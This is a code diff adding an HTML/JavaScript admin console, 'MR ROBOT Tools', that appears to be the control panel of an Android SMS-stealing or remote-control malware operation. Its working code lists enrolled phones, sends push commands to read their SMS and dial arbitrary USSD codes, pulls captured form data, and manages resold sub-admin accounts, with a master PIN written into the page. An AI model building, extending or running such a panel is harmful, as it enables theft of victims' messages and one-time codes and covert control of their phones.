@@ -1,0 +1,530 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>MR ROBOT Tools</title>
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+body{background:#0f172a;color:#f1f5f9;font-family:system-ui,sans-serif;min-height:100vh}
+.hdr{background:#1e293b;border-bottom:1px solid #334155;padding:14px 20px;display:flex;align-items:center;gap:12px}
+.hdr h1{font-size:18px;font-weight:800;color:#f1f5f9}
+.hdr .badge{background:#6366f1;color:#fff;font-size:10px;font-weight:700;padding:2px 8px;border-radius:99px;letter-spacing:.5px}
+.tabs{display:flex;gap:0;background:#1e293b;border-bottom:1px solid #334155}
+.tab{padding:12px 20px;font-size:13px;font-weight:600;cursor:pointer;color:#94a3b8;border-bottom:2px solid transparent;transition:all .15s}
+.tab.active{color:#6366f1;border-bottom-color:#6366f1}
+.tab:hover:not(.active){color:#f1f5f9}
+.page{display:none;padding:20px;max-width:900px;margin:0 auto}
+.page.active{display:block}
+.card{background:#1e293b;border:1px solid #334155;border-radius:12px;padding:20px;margin-bottom:16px}
+.card h2{font-size:14px;font-weight:700;color:#f1f5f9;margin-bottom:16px;display:flex;align-items:center;gap:8px}
+label{display:block;font-size:11px;font-weight:700;color:#94a3b8;letter-spacing:.8px;text-transform:uppercase;margin-bottom:6px}
+input,select,textarea{width:100%;background:#0f172a;border:1.5px solid #334155;border-radius:8px;padding:10px 12px;color:#f1f5f9;font-size:14px;outline:none;transition:border .15s}
+input:focus,select:focus,textarea:focus{border-color:#6366f1}
+textarea{min-height:100px;resize:vertical;font-family:monospace;font-size:13px}
+.row{display:grid;grid-template-columns:1fr 1fr;gap:12px}
+.row3{display:grid;grid-template-columns:1fr 1fr 1fr;gap:12px}
+.btn{padding:10px 20px;border-radius:8px;border:none;font-weight:700;font-size:14px;cursor:pointer;transition:all .15s}
+.btn-primary{background:#6366f1;color:#fff}
+.btn-primary:hover{background:#4f46e5}
+.btn-primary:disabled{background:#334155;color:#64748b;cursor:not-allowed}
+.btn-red{background:#ef4444;color:#fff}
+.btn-red:hover{background:#dc2626}
+.btn-green{background:#22c55e;color:#fff}
+.btn-green:hover{background:#16a34a}
+.btn-ghost{background:#334155;color:#f1f5f9}
+.btn-ghost:hover{background:#475569}
+.btns{display:flex;gap:8px;flex-wrap:wrap;margin-top:12px}
+.resp{background:#0f172a;border:1px solid #334155;border-radius:8px;padding:14px;margin-top:12px;font-family:monospace;font-size:12px;white-space:pre-wrap;word-break:break-all;max-height:400px;overflow-y:auto;color:#22c55e}
+.resp.err{color:#ef4444}
+.status{font-size:11px;font-weight:700;padding:2px 8px;border-radius:99px}
+.s2{background:#22c55e22;color:#22c55e}
+.s4{background:#f59e0b22;color:#f59e0b}
+.s5{background:#ef444422;color:#ef4444}
+.field{margin-bottom:14px}
+.device-list{display:flex;flex-direction:column;gap:8px;max-height:300px;overflow-y:auto}
+.device-item{background:#0f172a;border:1.5px solid #334155;border-radius:8px;padding:10px 14px;cursor:pointer;transition:all .15s;display:flex;align-items:center;justify-content:space-between}
+.device-item:hover{border-color:#6366f1}
+.device-item.selected{border-color:#6366f1;background:#1e293b}
+.device-name{font-weight:700;font-size:13px}
+.device-id{font-size:10px;color:#94a3b8;font-family:monospace}
+.setup-overlay{position:fixed;inset:0;background:#0f172a;display:flex;align-items:center;justify-content:center;z-index:100}
+.setup-box{background:#1e293b;border:1px solid #334155;border-radius:16px;padding:32px;width:400px;text-align:center}
+.setup-box h2{font-size:20px;font-weight:800;margin-bottom:8px}
+.setup-box p{font-size:13px;color:#94a3b8;margin-bottom:24px}
+.tag{display:inline-block;font-size:10px;font-weight:700;padding:2px 7px;border-radius:4px;font-family:monospace}
+.tag-get{background:#22c55e22;color:#22c55e}
+.tag-post{background:#6366f122;color:#6366f1}
+.tag-del{background:#ef444422;color:#ef4444}
+.tag-patch{background:#f59e0b22;color:#f59e0b}
+.info{font-size:12px;color:#94a3b8;margin-top:4px}
+.sep{height:1px;background:#334155;margin:16px 0}
+.hdr-row{display:flex;gap:8px;align-items:center;margin-bottom:8px}
+.hdr-row input{flex:1}
+.hdr-row button{flex-shrink:0;padding:8px 12px;font-size:12px}
+.copy-btn{background:none;border:none;color:#6366f1;cursor:pointer;font-size:12px;padding:0;font-weight:700}
+</style>
+</head>
+<body>
+
+<div class="setup-overlay" id="setup">
+  <div class="setup-box">
+    <div style="font-size:36px;margin-bottom:12px">🔧</div>
+    <h2>MR ROBOT Tools</h2>
+    <p>Enter your API credentials to get started</p>
+    <div class="field" style="text-align:left">
+      <label>Panel Base URL</label>
+      <input id="s-base" type="text" value="https://mr-panel.pages.dev" placeholder="https://mr-panel.pages.dev" />
+    </div>
+    <div class="field" style="text-align:left">
+      <label>API Secret Key (x-api-key)</label>
+      <input id="s-key" type="password" placeholder="Your API_SECRET" />
+    </div>
+    <div class="field" style="text-align:left">
+      <label>App ID (default)</label>
+      <input id="s-app" type="text" placeholder="SKY-APP-2026-X9F3" />
+    </div>
+    <button class="btn btn-primary" style="width:100%;margin-top:8px" onclick="saveSetup()">Save & Continue</button>
+  </div>
+</div>
+
+<div class="hdr">
+  <span style="font-size:24px">🤖</span>
+  <h1>MR ROBOT Tools</h1>
+  <span class="badge">ADMIN</span>
+  <div style="flex:1"></div>
+  <button class="btn btn-ghost" style="font-size:12px;padding:6px 12px" onclick="resetSetup()">⚙️ Settings</button>
+</div>
+
+<div class="tabs">
+  <div class="tab active" onclick="switchTab('url')">🌐 URL Tester</div>
+  <div class="tab" onclick="switchTab('fcm')">📲 FCM Sender</div>
+  <div class="tab" onclick="switchTab('devices')">📱 Devices</div>
+  <div class="tab" onclick="switchTab('apps')">🗂️ Apps</div>
+</div>
+
+<!-- URL TESTER -->
+<div class="page active" id="page-url">
+  <div class="card">
+    <h2>🌐 URL Tester</h2>
+    <div class="row" style="margin-bottom:12px">
+      <div class="field" style="margin:0">
+        <label>Method</label>
+        <select id="url-method">
+          <option>GET</option><option>POST</option><option>PATCH</option>
+          <option>DELETE</option><option>PUT</option>
+        </select>
+      </div>
+      <div class="field" style="margin:0">
+        <label>URL</label>
+        <input id="url-input" placeholder="/api/devices?appId=SKY-APP-2026-X9F3" />
+      </div>
+    </div>
+    <div class="field">
+      <label>Custom Headers (one per line: Key: Value)</label>
+      <textarea id="url-headers" rows="3" placeholder="Content-Type: application/json&#10;x-master-pin: neon"></textarea>
+    </div>
+    <div class="field" id="url-body-wrap">
+      <label>Request Body (JSON)</label>
+      <textarea id="url-body" rows="4" placeholder='{"key":"value"}'></textarea>
+    </div>
+    <div class="btns">
+      <button class="btn btn-primary" id="url-send-btn" onclick="sendRequest()">▶ Send</button>
+      <button class="btn btn-ghost" onclick="clearUrl()">Clear</button>
+      <span id="url-status" style="align-self:center"></span>
+    </div>
+    <div id="url-resp" class="resp" style="display:none"></div>
+  </div>
+
+  <div class="card">
+    <h2>⚡ Quick Requests</h2>
+    <div style="display:flex;flex-wrap:wrap;gap:8px">
+      <button class="btn btn-ghost" style="font-size:12px" onclick="quick('GET','/api/healthz')">Health Check</button>
+      <button class="btn btn-ghost" style="font-size:12px" onclick="quickAppId('GET','/api/devices?appId=')">Get Devices</button>
+      <button class="btn btn-ghost" style="font-size:12px" onclick="quickAppId('GET','/api/messages?appId=')">Get Messages</button>
+      <button class="btn btn-ghost" style="font-size:12px" onclick="quickAppId('GET','/api/data?appId=')">Get Form Data</button>
+      <button class="btn btn-ghost" style="font-size:12px" onclick="quick('GET','/api/master/apps','neon')">Master Apps</button>
+      <button class="btn btn-ghost" style="font-size:12px" onclick="quick('GET','/api/stats')">Stats</button>
+      <button class="btn btn-ghost" style="font-size:12px" onclick="quick('GET','/api/apps')">All Apps</button>
+    </div>
+  </div>
+</div>
+
+<!-- FCM SENDER -->
+<div class="page" id="page-fcm">
+  <div class="card">
+    <h2>📲 FCM Sender</h2>
+    <div class="row" style="margin-bottom:14px">
+      <div class="field" style="margin:0">
+        <label>App ID</label>
+        <input id="fcm-appid" placeholder="SKY-APP-2026-X9F3" oninput="loadFcmDevices()" />
+      </div>
+      <div class="field" style="margin:0">
+        <label>Device ID (manual)</label>
+        <input id="fcm-deviceid" placeholder="Auto-filled from device list" />
+      </div>
+    </div>
+
+    <div class="field">
+      <label>Command Type</label>
+      <select id="fcm-cmd" onchange="updateFcmBody()">
+        <option value="get_sms">📩 Get SMS (get_sms)</option>
+        <option value="ussd">📞 USSD Code (ussd)</option>
+        <option value="online_check">🟢 Online Check</option>
+        <option value="admin_update">🔐 Admin Update (enable limit)</option>
+        <option value="custom">✏️ Custom JSON</option>
+      </select>
+    </div>
+
+    <div id="ussd-field" class="field" style="display:none">
+      <label>USSD Code</label>
+      <input id="fcm-ussd" placeholder="*99#" />
+    </div>
+
+    <div id="limit-field" class="field" style="display:none">
+      <label>Limit Digits</label>
+      <input id="fcm-digits" placeholder="4" />
+    </div>
+
+    <div class="field">
+      <label>Custom Payload (JSON)</label>
+      <textarea id="fcm-body" rows="5" placeholder='{"action":"get_sms","deviceId":"..."}'></textarea>
+    </div>
+
+    <div class="btns">
+      <button class="btn btn-primary" onclick="sendFcm()">📲 Send FCM</button>
+      <button class="btn btn-ghost" onclick="sendOnlineCheck()">🟢 Online Check All</button>
+    </div>
+    <div id="fcm-resp" class="resp" style="display:none"></div>
+  </div>
+
+  <div class="card">
+    <h2>📱 Pick Device</h2>
+    <button class="btn btn-ghost" style="font-size:12px;margin-bottom:12px" onclick="loadFcmDevices()">🔄 Load Devices</button>
+    <div class="device-list" id="fcm-devices"><p style="color:#64748b;font-size:13px">Enter App ID above and click Load</p></div>
+  </div>
+</div>
+
+<!-- DEVICES -->
+<div class="page" id="page-devices">
+  <div class="card">
+    <h2>📱 Device List</h2>
+    <div class="row" style="margin-bottom:12px">
+      <div class="field" style="margin:0">
+        <label>App ID</label>
+        <input id="dev-appid" placeholder="SKY-APP-2026-X9F3" />
+      </div>
+      <div style="display:flex;align-items:flex-end;gap:8px">
+        <button class="btn btn-primary" onclick="loadDevices()">Load</button>
+        <button class="btn btn-ghost" onclick="document.getElementById('dev-appid').value='';loadDevices()">All</button>
+      </div>
+    </div>
+    <div id="dev-list" style="color:#64748b;font-size:13px">Click Load to fetch devices</div>
+  </div>
+</div>
+
+<!-- APPS -->
+<div class="page" id="page-apps">
+  <div class="card">
+    <h2>🗂️ Sub-Admin Apps</h2>
+    <div class="field">
+      <label>Master PIN</label>
+      <input id="app-pin" type="password" placeholder="neon" value="" />
+    </div>
+    <div class="btns">
+      <button class="btn btn-primary" onclick="loadApps()">Load Apps</button>
+    </div>
+    <div id="app-list" style="margin-top:16px;color:#64748b;font-size:13px">Enter master PIN and click Load</div>
+  </div>
+</div>
+
+<script>
+let CFG = {};
+
+function loadCfg() {
+  try { CFG = JSON.parse(localStorage.getItem('mrtools_cfg') || '{}'); } catch { CFG = {}; }
+  if (CFG.base && CFG.key) {
+    document.getElementById('setup').style.display = 'none';
+    document.getElementById('s-base').value = CFG.base;
+    document.getElementById('s-key').value = CFG.key;
+    document.getElementById('s-app').value = CFG.app || '';
+    document.getElementById('fcm-appid').value = CFG.app || '';
+    document.getElementById('dev-appid').value = CFG.app || '';
+  }
+}
+
+function saveSetup() {
+  const base = document.getElementById('s-base').value.trim().replace(/\/+$/, '');
+  const key  = document.getElementById('s-key').value.trim();
+  const app  = document.getElementById('s-app').value.trim();
+  if (!base || !key) { alert('Base URL and API Key required!'); return; }
+  CFG = { base, key, app };
+  localStorage.setItem('mrtools_cfg', JSON.stringify(CFG));
+  document.getElementById('setup').style.display = 'none';
+  document.getElementById('fcm-appid').value = app;
+  document.getElementById('dev-appid').value = app;
+}
+
+function resetSetup() {
+  document.getElementById('setup').style.display = 'flex';
+}
+
+function switchTab(id) {
+  document.querySelectorAll('.tab').forEach((t,i) => {
+    const ids = ['url','fcm','devices','apps'];
+    t.classList.toggle('active', ids[i] === id);
+  });
+  document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+  document.getElementById('page-' + id).classList.add('active');
+}
+
+// ── URL TESTER ────────────────────────────────────────────────────────────────
+document.getElementById('url-method').addEventListener('change', function() {
+  document.getElementById('url-body-wrap').style.display = this.value === 'GET' ? 'none' : 'block';
+});
+document.getElementById('url-body-wrap').style.display = 'none';
+
+async function sendRequest() {
+  const method = document.getElementById('url-method').value;
+  let url = document.getElementById('url-input').value.trim();
+  if (!url) return alert('Enter a URL');
+  if (url.startsWith('/')) url = CFG.base + url;
+  
+  const hdrsRaw = document.getElementById('url-headers').value.trim();
+  const headers = { 'x-api-key': CFG.key };
+  hdrsRaw.split('\n').forEach(l => {
+    const idx = l.indexOf(':');
+    if (idx > 0) headers[l.slice(0, idx).trim()] = l.slice(idx+1).trim();
+  });
+  
+  const opts = { method, headers };
+  if (method !== 'GET') {
+    const body = document.getElementById('url-body').value.trim();
+    if (body) { opts.body = body; headers['Content-Type'] = 'application/json'; }
+  }
+  
+  const btn = document.getElementById('url-send-btn');
+  btn.disabled = true; btn.textContent = 'Sending…';
+  const st = document.getElementById('url-status');
+  const resp = document.getElementById('url-resp');
+  
+  try {
+    const t0 = Date.now();
+    const r = await fetch(url, opts);
+    const ms = Date.now() - t0;
+    const text = await r.text();
+    let display = text;
+    try { display = JSON.stringify(JSON.parse(text), null, 2); } catch {}
+    
+    const cls = r.status < 300 ? 's2' : r.status < 500 ? 's4' : 's5';
+    st.innerHTML = `<span class="status ${cls}">${r.status} ${r.statusText}</span> <span style="font-size:11px;color:#64748b">${ms}ms</span>`;
+    resp.className = 'resp' + (r.status >= 400 ? ' err' : '');
+    resp.textContent = display;
+    resp.style.display = 'block';
+  } catch(e) {
+    st.innerHTML = '<span class="status s5">Network Error</span>';
+    resp.className = 'resp err';
+    resp.textContent = e.message;
+    resp.style.display = 'block';
+  } finally {
+    btn.disabled = false; btn.textContent = '▶ Send';
+  }
+}
+
+function clearUrl() {
+  document.getElementById('url-input').value = '';
+  document.getElementById('url-headers').value = '';
+  document.getElementById('url-body').value = '';
+  document.getElementById('url-resp').style.display = 'none';
+  document.getElementById('url-status').innerHTML = '';
+}
+
+function quick(method, path, masterPin) {
+  document.getElementById('url-method').value = method;
+  document.getElementById('url-input').value = path;
+  document.getElementById('url-headers').value = masterPin ? 'x-master-pin: ' + masterPin : '';
+  document.getElementById('url-body-wrap').style.display = method === 'GET' ? 'none' : 'block';
+  sendRequest();
+}
+
+function quickAppId(method, path) {
+  const appId = CFG.app || prompt('Enter App ID:');
+  if (appId) quick(method, path + appId);
+}
+
+// ── FCM SENDER ───────────────────────────────────────────────────────────────
+function updateFcmBody() {
+  const cmd = document.getElementById('fcm-cmd').value;
+  const devId = document.getElementById('fcm-deviceid').value;
+  document.getElementById('ussd-field').style.display = cmd === 'ussd' ? 'block' : 'none';
+  document.getElementById('limit-field').style.display = cmd === 'admin_update' ? 'block' : 'none';
+  
+  if (cmd === 'custom') return;
+  let payload = {};
+  if (cmd === 'get_sms') payload = { action: 'get_sms', deviceId: devId };
+  else if (cmd === 'ussd') payload = { action: 'ussd', deviceId: devId, code: document.getElementById('fcm-ussd').value, simSlot: 0 };
+  else if (cmd === 'online_check') payload = { action: 'online_check', deviceId: devId };
+  else if (cmd === 'admin_update') payload = { action: 'admin_update', deviceId: devId, digits: document.getElementById('fcm-digits').value, state: 'on' };
+  document.getElementById('fcm-body').value = JSON.stringify(payload, null, 2);
+}
+
+async function loadFcmDevices() {
+  const appId = document.getElementById('fcm-appid').value.trim();
+  if (!appId) return;
+  const el = document.getElementById('fcm-devices');
+  el.innerHTML = '<p style="color:#94a3b8;font-size:13px">Loading…</p>';
+  try {
+    const r = await fetch(CFG.base + '/api/devices?appId=' + encodeURIComponent(appId), { headers: { 'x-api-key': CFG.key } });
+    const devices = await r.json();
+    if (!Array.isArray(devices) || devices.length === 0) {
+      el.innerHTML = '<p style="color:#64748b;font-size:13px">No devices found</p>'; return;
+    }
+    el.innerHTML = devices.map(d => `
+      <div class="device-item" onclick="selectDevice('${d.deviceId}','${d.name||d.deviceId}')">
+        <div>
+          <div class="device-name">${d.name || 'Unknown'}</div>
+          <div class="device-id">${d.deviceId}</div>
+        </div>
+        <button class="btn btn-primary" style="font-size:11px;padding:6px 10px" onclick="event.stopPropagation();quickFcm('${d.deviceId}')">Send</button>
+      </div>`).join('');
+  } catch(e) {
+    el.innerHTML = '<p style="color:#ef4444;font-size:13px">Error: ' + e.message + '</p>';
+  }
+}
+
+function selectDevice(deviceId, name) {
+  document.getElementById('fcm-deviceid').value = deviceId;
+  document.querySelectorAll('.device-item').forEach(el => el.classList.remove('selected'));
+  event.currentTarget.classList.add('selected');
+  updateFcmBody();
+}
+
+function quickFcm(deviceId) {
+  document.getElementById('fcm-deviceid').value = deviceId;
+  updateFcmBody();
+  sendFcm();
+}
+
+async function sendFcm() {
+  const appId = document.getElementById('fcm-appid').value.trim();
+  const deviceId = document.getElementById('fcm-deviceid').value.trim();
+  if (!deviceId) return alert('Select a device or enter Device ID');
+  
+  let payload;
+  try { payload = JSON.parse(document.getElementById('fcm-body').value); }
+  catch { return alert('Invalid JSON in payload'); }
+  
+  const resp = document.getElementById('fcm-resp');
+  try {
+    const r = await fetch(CFG.base + '/api/fcm/send', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json', 'x-api-key': CFG.key },
+      body: JSON.stringify({ deviceId, data: payload })
+    });
+    const json = await r.json();
+    resp.className = 'resp' + (r.ok ? '' : ' err');
+    resp.textContent = JSON.stringify(json, null, 2);
+    resp.style.display = 'block';
+  } catch(e) {
+    resp.className = 'resp err';
+    resp.textContent = e.message;
+    resp.style.display = 'block';
+  }
+}
+
+async function sendOnlineCheck() {
+  const appId = document.getElementById('fcm-appid').value.trim();
+  if (!appId) return alert('Enter App ID first');
+  const resp = document.getElementById('fcm-resp');
+  try {
+    const r = await fetch(CFG.base + '/api/fcm/online-check', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json', 'x-api-key': CFG.key },
+      body: JSON.stringify({ appId })
+    });
+    const json = await r.json();
+    resp.textContent = JSON.stringify(json, null, 2);
+    resp.style.display = 'block';
+  } catch(e) {
+    resp.textContent = e.message;
+    resp.style.display = 'block';
+  }
+}
+
+// ── DEVICES ──────────────────────────────────────────────────────────────────
+async function loadDevices() {
+  const appId = document.getElementById('dev-appid').value.trim();
+  const el = document.getElementById('dev-list');
+  el.innerHTML = '<p style="color:#94a3b8;font-size:13px">Loading…</p>';
+  try {
+    const url = CFG.base + '/api/devices' + (appId ? '?appId=' + encodeURIComponent(appId) : '');
+    const r = await fetch(url, { headers: { 'x-api-key': CFG.key } });
+    const devices = await r.json();
+    if (!Array.isArray(devices) || devices.length === 0) {
+      el.innerHTML = '<p style="color:#64748b;font-size:13px">No devices</p>'; return;
+    }
+    el.innerHTML = `<p style="font-size:12px;color:#94a3b8;margin-bottom:12px">${devices.length} device(s)</p>` +
+      `<table style="width:100%;border-collapse:collapse;font-size:12px">
+        <tr style="color:#64748b;text-align:left">
+          <th style="padding:6px;border-bottom:1px solid #334155">Name</th>
+          <th style="padding:6px;border-bottom:1px solid #334155">Device ID</th>
+          <th style="padding:6px;border-bottom:1px solid #334155">App</th>
+          <th style="padding:6px;border-bottom:1px solid #334155">User</th>
+        </tr>
+        ${devices.map(d => `<tr style="border-bottom:1px solid #1e293b">
+          <td style="padding:8px 6px;font-weight:700">${d.name || '—'}</td>
+          <td style="padding:8px 6px;font-family:monospace;font-size:11px;color:#6366f1">${d.deviceId}</td>
+          <td style="padding:8px 6px;font-size:11px;color:#94a3b8">${d.appId}</td>
+          <td style="padding:8px 6px;font-size:11px;color:#94a3b8">${d.userId || '—'}</td>
+        </tr>`).join('')}
+      </table>`;
+  } catch(e) {
+    el.innerHTML = '<p style="color:#ef4444;font-size:13px">Error: ' + e.message + '</p>';
+  }
+}
+
+// ── APPS ─────────────────────────────────────────────────────────────────────
+async function loadApps() {
+  const pin = document.getElementById('app-pin').value.trim();
+  if (!pin) return alert('Enter Master PIN');
+  const el = document.getElementById('app-list');
+  el.innerHTML = '<p style="color:#94a3b8;font-size:13px">Loading…</p>';
+  try {
+    const r = await fetch(CFG.base + '/api/master/apps', {
+      headers: { 'x-api-key': CFG.key, 'x-master-pin': pin }
+    });
+    const apps = await r.json();
+    if (!Array.isArray(apps) || apps.length === 0) {
+      el.innerHTML = '<p style="color:#64748b;font-size:13px">No apps found</p>'; return;
+    }
+    el.innerHTML = apps.map(a => `
+      <div style="background:#0f172a;border:1px solid #334155;border-radius:8px;padding:12px;margin-bottom:8px">
+        <div style="display:flex;justify-content:space-between;align-items:center">
+          <div>
+            <div style="font-weight:700;font-size:13px">${a.name}</div>
+            <div style="font-family:monospace;font-size:11px;color:#6366f1;margin-top:2px">${a.appId}</div>
+          </div>
+          <div style="text-align:right">
+            <div style="font-size:11px;color:#94a3b8">PIN: <span style="color:#f1f5f9;font-weight:700">${a.pin}</span></div>
+            <div style="font-size:11px;color:#94a3b8">Sessions: ${a.activeSessions}/${a.loginLimit}</div>
+          </div>
+        </div>
+        <div style="margin-top:8px;font-size:11px;display:flex;gap:8px;align-items:center">
+          <span style="color:${a.status==='active'?'#22c55e':'#ef4444'};font-weight:700">${a.status}</span>
+          <button class="copy-btn" onclick="navigator.clipboard.writeText('${CFG.base}/preview/dashboard/WebDashboard?appId=${a.appId}')">📋 Copy Sub-Admin URL</button>
+        </div>
+      </div>`).join('');
+  } catch(e) {
+    el.innerHTML = '<p style="color:#ef4444;font-size:13px">Error: ' + e.message + '</p>';
+  }
+}
+
+// init
+loadCfg();
+document.getElementById('fcm-cmd').addEventListener('change', updateFcmBody);
+document.getElementById('fcm-ussd').addEventListener('input', updateFcmBody);
+document.getElementById('fcm-digits').addEventListener('input', updateFcmBody);
+document.getElementById('fcm-deviceid').addEventListener('input', updateFcmBody);
+</script>
+</body>
+</html>
